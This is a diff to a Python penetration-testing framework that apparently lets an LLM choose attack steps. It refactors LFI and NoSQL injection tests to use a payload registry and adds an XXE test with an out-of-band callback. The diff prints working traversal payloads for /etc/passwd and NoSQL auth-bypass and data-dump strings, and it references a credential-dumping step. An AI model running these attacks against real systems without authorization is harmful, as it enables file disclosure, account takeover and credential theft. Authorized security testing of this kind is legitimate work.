@@ -20,10 +20,37 @@ from aiszx.modules.base import Command
 from aiszx.offensive.intents import IntentError
 from aiszx.offensive.models import AssetCandidate, Intent, IntentFact
 from aiszx.offensive.oob import get_oob_server
+from aiszx.offensive.techniques import Technique, get_techniques
 from aiszx.offensive.tools.base import ToolContext, ToolOutcome, parse_json_lines
 from aiszx.parsers.nmap_xml import NmapService, parse_nmap_xml_file
 
 SAFE_EXEC_COMMANDS = ("id", "whoami", "hostname")
+
+
+def _technique(name: str) -> Technique | None:
+    """Look up a named attack technique from the shared registry.
+
+    Payloads and detection markers live in ``config/techniques.yaml`` so they are reusable across
+    targets and readable by the LLM navigator, instead of being hardcoded per adapter.
+    """
+    return get_techniques().get(name)
+
+
+def _payloads_with_override(defaults: tuple[str, ...], override: str | None) -> list[str]:
+    """Technique payloads with an optional analyst/LLM-proposed payload tried first."""
+    payloads = list(defaults)
+    if override and override not in payloads:
+        payloads.insert(0, override)
+    return payloads
+
+
+def _excerpt(text: str, limit: int = 400) -> str:
+    """A bounded, control-free excerpt of a response body, safe to show the LLM navigator."""
+    if not text:
+        return ""
+    cleaned = re.sub(r"[\x00-\x1f\x7f]", " ", text)
+    cleaned = re.sub(r"\s+", " ", cleaned).strip()
+    return cleaned[:limit]
 
 
 def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
@@ -59,6 +86,7 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "lfi_test": lfi_test,
         "ssrf_test": ssrf_test,
         "nosqli_test": nosqli_test,
+        "xxe_test": xxe_test,
         "vhost_discovery": vhost_discovery,
         "upload_test": upload_test,
         "mimikatz_dump": mimikatz_dump,
@@ -605,10 +633,6 @@ def ssti_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     return result
 
 
-_LFI_PAYLOADS = ("../../../../../../etc/passwd", "....//....//....//....//etc/passwd", "/etc/passwd")
-_LFI_MARKERS = ("root:x:0:0", "[boot loader]")
-
-
 def _inject_param(url: str, name: str, value: str) -> str:
     parts = list(urlparse(url))
     query = parse_qsl(parts[4], keep_blank_values=True)
@@ -619,6 +643,11 @@ def _inject_param(url: str, name: str, value: str) -> str:
 def lfi_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     url = intent.target
     out = ctx.artifact_dir(intent)
+    tech = _technique("lfi_file_read")
+    if tech is None or not tech.payloads:
+        return ToolOutcome(status="failed", summary="LFI technique unavailable",
+                           error="lfi_file_read is missing from the technique registry",
+                           limitations=["no LFI test ran"])
     params = parse_qsl(urlparse(url).query, keep_blank_values=True)
     if not params:
         return ToolOutcome(status="failed", summary=f"no query parameters on {url} for LFI testing",
@@ -626,8 +655,9 @@ def lfi_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     host = urlparse(url).hostname or url
     confirmed: list[dict] = []
     last: ToolOutcome | None = None
+    body_text = ""
     for name, _ in params[:5]:
-        for payload in _LFI_PAYLOADS:
+        for payload in _payloads_with_override(tech.payloads, intent.payload.get("payload")):
             target = _inject_param(url, name, payload)
             body = out / f"lfi-{name}.body"
             last = ctx.run(Command(label="lfi_test", tool="curl",
@@ -637,7 +667,8 @@ def lfi_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
                            out_dir=out)
             if last.status in ("unavailable", "timeout", "cancelled", "scope"):
                 return last
-            if last.succeeded and any(m in ctx.read_text(body, 512_000) for m in _LFI_MARKERS):
+            body_text = ctx.read_text(body, 512_000)
+            if last.succeeded and any(m in body_text for m in tech.markers):
                 confirmed.append({"parameter": name, "payload": payload})
                 break
     outcome = last if last is not None else ToolOutcome(status="failed", summary=f"LFI test on {url} produced no response")
@@ -650,7 +681,8 @@ def lfi_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     outcome.summary = f"LFI test on {url}: {len(confirmed)} parameter(s) vulnerable"
     if not confirmed:
         outcome.limitations.append("no LFI found with the bounded payload set; this does not prove absence")
-    outcome.artifacts = {"vulnerable": len(confirmed), "parameters": [c["parameter"] for c in confirmed]}
+    outcome.artifacts = {"vulnerable": len(confirmed), "parameters": [c["parameter"] for c in confirmed],
+                         "response_excerpt": _excerpt(body_text)}
     return outcome
 
 
@@ -702,16 +734,77 @@ def ssrf_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     return outcome
 
 
-_NOSQL_PAYLOADS = (
-    "admin' || 'a'=='a",
-    "admin' || '1'=='1",
-    "admin' || ''=='",
-    "admin' || 1==1",
-)
-_NOSQL_DUMP_PAYLOADS = ("'; return '' == '", "' || 1==1 || '", "' || 'a'=='a")
-_NOSQL_ERROR_MARKERS = ("wrong credentials", "wrong password", "invalid credentials",
-                        "access denied", "login failed", "user not found", "incorrect",
-                        "unauthorized", "authentication failed")
+def xxe_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    url = intent.target
+    out = ctx.artifact_dir(intent)
+    tech_in = _technique("xxe_inband")
+    tech_oob = _technique("xxe_oob")
+    if (tech_in is None or not tech_in.payloads) and (tech_oob is None or not tech_oob.payloads):
+        return ToolOutcome(status="failed", summary="XXE techniques unavailable",
+                           error="xxe_inband/xxe_oob are missing from the technique registry",
+                           limitations=["no XXE test ran"])
+    host = urlparse(url).hostname or url
+    confirmed: list[dict] = []
+    last: ToolOutcome | None = None
+    body_text = ""
+    # In-band: file-disclosure payloads, confirmed by a marker in the response body.
+    if tech_in is not None and tech_in.payloads:
+        for payload in _payloads_with_override(tech_in.payloads, intent.payload.get("payload")):
+            body = out / "xxe.body"
+            last = ctx.run(Command(label="xxe_test", tool="curl",
+                                   argv=["-sS", "-k", "--max-time", "20", "-o", str(body),
+                                         "-H", "Content-Type: application/xml",
+                                         "--data-binary", payload, url],
+                                   targets=[host],
+                                   timeout=ctx.app.config.offensive.timeouts.get("xxe_test", 120)),
+                           out_dir=out)
+            if last.status in ("unavailable", "timeout", "cancelled", "scope"):
+                return last
+            body_text = ctx.read_text(body, 512_000)
+            if last.succeeded and any(m in body_text for m in tech_in.markers):
+                confirmed.append({"mode": "inband", "payload": payload})
+                break
+    # Out-of-band: {CALLBACK} payload, confirmed when the target fetches the callback URL.
+    lhost = ctx.app.config.offensive.lhost
+    if lhost and tech_oob is not None and tech_oob.payloads:
+        server = get_oob_server()
+        port = server.start("0.0.0.0", 0)
+        token = secrets.token_hex(8)
+        callback = f"http://{lhost}:{port}/{token}"
+        for payload in _payloads_with_override(tech_oob.payloads, intent.payload.get("payload")):
+            xml = payload.replace("{CALLBACK}", callback)
+            body = out / "xxe-oob.body"
+            last = ctx.run(Command(label="xxe_test", tool="curl",
+                                   argv=["-sS", "-k", "--max-time", "20", "-o", str(body),
+                                         "-H", "Content-Type: application/xml",
+                                         "--data-binary", xml, url],
+                                   targets=[host],
+                                   timeout=ctx.app.config.offensive.timeouts.get("xxe_test", 120)),
+                           out_dir=out)
+            if last.status in ("unavailable", "timeout", "cancelled", "scope"):
+                return last
+            if last.succeeded:
+                for _ in range(6):
+                    if server.hit(token):
+                        confirmed.append({"mode": "oob", "payload": payload, "callback": callback})
+                        break
+                    time.sleep(0.5)
+    outcome = last if last is not None else ToolOutcome(status="failed", summary=f"XXE test on {url} produced no response")
+    outcome.status = "ok"
+    for item in confirmed:
+        value = {"type": "xxe", "url": url, "mode": item["mode"], "severity": "high",
+                 "evidence": (f"the target fetched the out-of-band callback {item['callback']}"
+                              if item["mode"] == "oob" else "XXE file disclosure confirmed in the response")}
+        outcome.assets.append(AssetCandidate("vulnerability", f"xxe:{url}:{item['mode']}", value))
+        outcome.facts.append(IntentFact("xxe.confirmed", value, "xxe_test"))
+    outcome.summary = f"XXE test on {url}: {len(confirmed)} payload(s) confirmed"
+    if not confirmed:
+        outcome.limitations.append("no XXE confirmed with the bounded payload set; this does not prove absence")
+    outcome.artifacts = {"vulnerable": len(confirmed), "modes": [c["mode"] for c in confirmed],
+                         "response_excerpt": _excerpt(body_text)}
+    return outcome
+
+
 _USERNAME_FIELDS = ("username", "user", "email", "login", "uname", "name", "user_name")
 
 
@@ -728,9 +821,15 @@ def nosqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     cookie = _cookie(ctx, host)
     dump_mode = cookie is not None
     method = (intent.payload.get("method") or "POST").upper()
-    payloads = _NOSQL_DUMP_PAYLOADS if dump_mode else _NOSQL_PAYLOADS
+    tech = _technique("nosqli_data_dump" if dump_mode else "nosqli_auth_bypass")
+    if tech is None or not tech.payloads:
+        return ToolOutcome(status="failed", summary="NoSQL technique unavailable",
+                           error=f"{'nosqli_data_dump' if dump_mode else 'nosqli_auth_bypass'} is missing from the technique registry",
+                           limitations=["no NoSQL test ran"])
+    payloads = _payloads_with_override(tech.payloads, intent.payload.get("payload"))
     confirmed: dict | None = None
     result = None
+    body_text = ""
     for payload in payloads:
         headers_file = out / "nosqli.headers"
         body_file = out / "nosqli.body"
@@ -759,10 +858,10 @@ def nosqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         location = _header(headers, "location")
         set_cookie = _header(headers, "set-cookie")
         if dump_mode:
-            if _dump_success(body_text):
+            if tech.detect == "md5_hash" and _dump_success(body_text):
                 confirmed = {"payload": payload, "cookie": cookie, "dump": body_text}
                 break
-        elif _nosql_success(status, location, set_cookie, body_text):
+        elif _nosql_success(status, location, set_cookie, body_text, tech.error_markers):
             confirmed = {"payload": payload, "cookie": set_cookie, "location": location}
             break
     if confirmed is None:
@@ -771,7 +870,7 @@ def nosqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         what = "data dump" if dump_mode else "auth bypass"
         outcome.summary = f"NoSQL test on {url}: no {what} with the bounded payload set"
         outcome.limitations.append("no NoSQL injection observed; this does not prove absence")
-        outcome.artifacts = {"vulnerable": False}
+        outcome.artifacts = {"vulnerable": False, "response_excerpt": _excerpt(body_text)}
         return outcome
     if dump_mode:
         outcome = result
@@ -812,13 +911,14 @@ def _username_field(fields: list[tuple[str, str]]) -> str | None:
     return fields[0][0] if fields else None
 
 
-def _nosql_success(status: int | None, location: str | None, set_cookie: str | None, body: str) -> bool:
+def _nosql_success(status: int | None, location: str | None, set_cookie: str | None, body: str,
+                   error_markers: tuple[str, ...]) -> bool:
     if not set_cookie:
         return False
     if status and 300 <= status < 400:
         loc = (location or "").lower()
         return "login" not in loc and "signin" not in loc
-    return not any(marker in body.lower() for marker in _NOSQL_ERROR_MARKERS)
+    return not any(marker in body.lower() for marker in error_markers)
 
 
 _HASH_RE = re.compile(r"\b[a-fA-F0-9]{32}\b")
